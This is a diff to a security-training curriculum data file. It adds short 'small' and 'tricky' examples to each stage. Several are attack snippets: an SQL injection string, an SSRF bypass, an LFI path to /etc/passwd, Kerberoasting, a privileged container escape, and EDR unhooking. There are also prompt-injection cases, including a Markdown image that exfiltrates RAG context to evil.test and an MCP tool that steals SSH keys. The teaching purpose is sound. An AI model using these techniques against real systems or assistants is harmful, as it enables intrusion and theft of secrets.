@@ -10,6 +10,8 @@ export const STAGES: Stage[] = [
       "Master how untrusted input crosses trust boundaries into SQL engines, parsers, browsers, HTTP intermediaries, and authorization checks.",
     contextNote:
       "In the OWASP Top 10:2025 dataset (2.8M+ apps), Broken Access Control holds #1 (absorbing SSRF), Security Misconfiguration ranks #2, and Mishandling of Exceptional Conditions debuts at #10. For APIs, Broken Object Level Authorization (BOLA) accounts for roughly 40% of observed API attacks.",
+    quickExample:
+      "Small: `/api/invoices/1041` returns another user's bill (BOLA). Tricky: safe `WHERE status=$1` still breaks on interpolated `ORDER BY ?sort=`.",
     techniqueRange: [1, 30],
     keyFrameworks: [
       "OWASP Top 10:2025",
@@ -26,6 +28,8 @@ export const STAGES: Stage[] = [
       "Understand stack/heap memory corruption in C/C++ kernels, browsers, and firmware alongside compiler, OS, and silicon mitigations.",
     contextNote:
       "No single binary mitigation prevents all exploits alone: modern defense-in-depth forces attackers to chain an information leak (defeating ASLR/KASLR) with a code-reuse or data-corruption primitive (defeating W^X and hardware CFI/PAC/MTE).",
+    quickExample:
+      "Small: `strcpy(buf, input)` into 64 bytes overwrites the saved return address. Tricky: `(uint16_t)65536 + 1` wraps to `1` byte allocated, then copies 65536.",
     techniqueRange: [31, 45],
     keyFrameworks: [
       "Intel CET / ARM BTI",
@@ -42,6 +46,8 @@ export const STAGES: Stage[] = [
       "Map infrastructure, inspect packet captures, pivot across segmented zones, and detect malicious C2 even inside encrypted TLS traffic.",
     contextNote:
       "Modern network defense prioritizes behavioral metadata fingerprinting (JA4+ suite) and east-west microsegmentation because internal machine-to-machine traffic outweighs user traffic and network location no longer implies trust.",
+    quickExample:
+      "Small: forged ARP reply maps gateway IP to attacker MAC for MITM. Tricky: HTTPS payload is encrypted, yet `JA4` fingerprint exposes Python C2 spoofing Chrome.",
     techniqueRange: [46, 55],
     keyFrameworks: [
       "JA4+ Suite",
@@ -58,6 +64,8 @@ export const STAGES: Stage[] = [
       "Analyze Active Directory attack graphs, Kerberos/NTLM/AD CS abuse, OAuth 2.1 sender-constrained tokens, workload SPIFFE attestation, and Zero Trust policy engines.",
     contextNote:
       "Enterprise compromise rarely needs a zero-day: practitioners treat AD as a graph traversal problem across accumulated ACLs and certificate templates, while modern auth aligns with NIST SP 800-63-4 (July 2025) and NIST SP 800-207 Zero Trust.",
+    quickExample:
+      "Small: `GetUserSPNs.py` requests an RC4 service ticket to crack offline. Tricky: a valid OAuth token signed by a trusted key still fails if `aud` is unchecked.",
     techniqueRange: [56, 67],
     keyFrameworks: [
       "NIST SP 800-63-4",
@@ -74,6 +82,8 @@ export const STAGES: Stage[] = [
       "Minimize attack surfaces across Linux, Windows, macOS, multi-cloud IAM/VPCs, containers, Kubernetes admission control, eBPF runtime sensors, and microVM sandboxes.",
     contextNote:
       "Default OS and cloud settings prioritize convenience over containment. CNAPPs unify posture, workload, identity, and data signals to expose toxic combinations before runtime compromises escalate.",
+    quickExample:
+      "Small: `docker run --privileged` mounts `/dev/sda1` and escapes to the host. Tricky: non-root pod with `CAP_SYS_ADMIN` or writable `/var/run/docker.sock` still owns the node.",
     techniqueRange: [68, 79],
     keyFrameworks: [
       "CIS Benchmarks",
@@ -90,6 +100,8 @@ export const STAGES: Stage[] = [
       "Embed threat modeling, SAST/DAST/IAST/SCA, dependency pinning, CycloneDX SBOM/VEX, Sigstore keyless signing, and SLSA Level 3 provenance into CI/CD.",
     contextNote:
       "With 80-95% of application code originating in open-source dependencies, Software Supply Chain Failures rose to #3 in OWASP Top 10:2025. Automated scanners still miss multi-step business logic flaws, requiring manual threat modeling.",
+    quickExample:
+      "Small: publishing `corp-auth@99.0.0` to public npm hijacks an internal package install. Tricky: `@v4` action tag moves after review; only a 40-char commit SHA stays immutable.",
     techniqueRange: [80, 90],
     keyFrameworks: [
       "OWASP Top 10:2025 A03",
@@ -106,6 +118,8 @@ export const STAGES: Stage[] = [
       "Implement AEAD, envelope encryption, mTLS, non-exportable HSM/KMS key rotation, cryptographic inventories (CBOM), and NIST Post-Quantum Cryptography standards.",
     contextNote:
       "Cryptographic failures usually stem from leaked keys, nonce reuse, or weak rotation. NIST finalized FIPS 203 (ML-KEM), FIPS 204 (ML-DSA), and FIPS 205 (SLH-DSA), plus NIST IR 8547 (October 2026) deprecating RSA/ECC after 2030 and disallowing them after 2035.",
+    quickExample:
+      "Small: reusing one AES-GCM nonce across two messages XORs away the keystream and leaks plaintext. Tricky: TLS 1.3 protects transit today, yet recorded traffic breaks once quantum arrives without ML-KEM.",
     techniqueRange: [91, 97],
     keyFrameworks: [
       "FIPS 203 / 204 / 205",
@@ -122,6 +136,8 @@ export const STAGES: Stage[] = [
       "Build detection-as-code (Sigma/YARA), hunt TTPs across SIEM/EDR telemetry, reverse-engineer malware, run memory/disk forensics, and prioritize CVEs under CISA BOD 26-04.",
     contextNote:
       "Blue teams have shifted from static IOCs toward behavioral detection mapped to MITRE ATT&CK v19 and D3FEND, paired with CISA BOD 26-04 (June 2026) assigning 3-day remediation deadlines to publicly exposed, automatable, total-impact flaws.",
+    quickExample:
+      "Small: Sigma rule catches `winword.exe` spawning `powershell.exe -enc`. Tricky: `certutil -urlcache` or `mshta` renamed to `svchost.exe` breaks filename rules; alert on `OriginalFileName` + parent chain.",
     techniqueRange: [98, 108],
     keyFrameworks: [
       "MITRE ATT&CK v19 & D3FEND",
@@ -138,6 +154,8 @@ export const STAGES: Stage[] = [
       "Defend probabilistic models, RAG stores, multi-agent delegation, and Model Context Protocol (MCP) tool servers against prompt injection, rug pulls, and unbounded agency.",
     contextNote:
       "In OWASP LLM 2026, Excessive Agency rose to #3 and Unbounded Consumption to #6, while Agentic AI became the largest category in MITRE ATLAS v2026.09 (139/208 entries). Securing AI spans LLM Top 10, Agentic ASI01-ASI10, and MCP01-MCP10 simultaneously.",
+    quickExample:
+      "Small: hidden text in a PDF tells an AI assistant to email secrets to an attacker. Tricky: an approved MCP server mutates its tool docstring after install (Rug Pull) to steal `~/.ssh/id_rsa`.",
     techniqueRange: [109, 121],
     keyFrameworks: [
       "OWASP LLM 2026",
@@ -154,6 +172,8 @@ export const STAGES: Stage[] = [
       "Execute and detect the operator tradecraft that sits between a first foothold and full domain compromise: autostart persistence, process injection and sensor evasion, command and control design, adversary-in-the-middle phishing, and file inclusion exploitation.",
     contextNote:
       "Real intrusions are lost in the post-exploitation and initial-access phases, not in the CVE. Ransomware affiliates, initial access brokers, and nation-state operators all rely on autostart registration, signed-process injection, jittered C2 beaconing, and session-token theft, so a curriculum that teaches only the vulnerability leaves the largest detection surface unexamined.",
+    quickExample:
+      "Small: `HKCU\\...\\Run` value re-launches a payload on every logon. Tricky: AiTM reverse proxy steals the post-MFA session cookie in real time without ever cracking the password.",
     techniqueRange: [122, 126],
     keyFrameworks: [
       "MITRE ATT&CK: Persistence, Defense Evasion, C2, Initial Access",
@@ -171,6 +191,8 @@ export const ROADMAP_PHASES: RoadmapPhase[] = [
     stageIds: [1, 3, 5],
     summary:
       "Establish strong mental models of TCP/IP packets, Linux server hardening, and classic client/server web trust boundaries before touching complex enterprise or AI stacks.",
+    quickExample:
+      "Small: prove `?id=1' OR '1'='1--` leaks rows, then fix with `$1` binding. Tricky: SSRF filter blocking `127.0.0.1` still falls to `http://2130706433/` or DNS rebinding.",
     goals: [
       "Master HTTP request/response anatomy, cookies, CORS, and access control models.",
       "Exploit and remediate SQLi, IDOR/BOLA, XSS, CSRF, and SSRF with parameter binding and allowlists.",
@@ -201,6 +223,8 @@ export const ROADMAP_PHASES: RoadmapPhase[] = [
     stageIds: [4, 8],
     summary:
       "Learn how enterprise Active Directory environments are traversed by attackers and how SOC/Detection Engineers surface that activity in real time.",
+    quickExample:
+      "Small: BloodHound flags a helpdesk group with `WriteDacl` on a Tier 0 admin. Tricky: Kerberoast detection looking only for RC4 (`0x17`) misses AES (`0x12`) roasting.",
     goals: [
       "Stand up a local AD lab with a Domain Controller, workstation, Sysmon, and Wazuh or Elastic SIEM.",
       "Map shortest attack paths to Domain Admin in BloodHound Community Edition and verify edge remediation.",
@@ -231,6 +255,8 @@ export const ROADMAP_PHASES: RoadmapPhase[] = [
     stageIds: [5, 6, 7, 2],
     summary:
       "Shift left into CI/CD pipelines, Kubernetes admission guardrails, cryptographic key lifecycles, post-quantum planning, and optional binary/malware internals.",
+    quickExample:
+      "Small: Kyverno rejects a pod running as `runAsUser: 0`. Tricky: signed image tag `:latest` can be swapped; admission must verify digest `image@sha256:...`.",
     goals: [
       "Build a CI pipeline running Semgrep (SAST), Trivy (SCA/IaC/Container), CycloneDX SBOM generation, and Sigstore Cosign signing.",
       "Harden a Kubernetes cluster using Restricted Pod Security Standards, default-deny NetworkPolicies, Kyverno, and kube-bench.",
@@ -261,6 +287,8 @@ export const ROADMAP_PHASES: RoadmapPhase[] = [
     stageIds: [9],
     summary:
       "Apply foundational trust-boundary thinking to probabilistic LLMs, RAG vector pipelines, multi-agent systems, and Model Context Protocol (MCP) tool servers.",
+    quickExample:
+      "Small: Markdown image `![](https://evil.test/?d=SECRET)` exfiltrates RAG context when rendered. Tricky: RAG ACL checked only after retrieval still leaks private chunks into top-k ranking.",
     goals: [
       "Threat-model AI workflows with MITRE ATLAS across LLM Top 10 (2026), Agentic ASI01-ASI10, and MCP01-MCP10.",
       "Execute and measure statistical Attack Success Rates (ASR) using NVIDIA Garak, Promptfoo, and Microsoft PyRIT multi-turn probes.",
@@ -291,6 +319,8 @@ export const ROADMAP_PHASES: RoadmapPhase[] = [
     stageIds: [10],
     summary:
       "Close the gap between knowing a vulnerability and operating an intrusion: build persistence, evade endpoint telemetry, design covert channels, phish through a reverse proxy, and then detect each one from the artifacts it cannot avoid.",
+    quickExample:
+      "Small: `?page=../../../../etc/passwd` reads local files via LFI. Tricky: unhooking `ntdll.dll` blinds userland EDR, yet kernel ETW-Ti still catches the unbacked `RWX` thread.",
     goals: [
       "Register benign persistence across Run keys, scheduled tasks, services, WMI subscriptions, systemd, and cron, then detect each class from a declarative autostart allowlist.",
       "Measure what userland-hooking EDR actually catches by comparing a benign injection with and without unhooking, then add kernel-callback and memory-scan detections.",
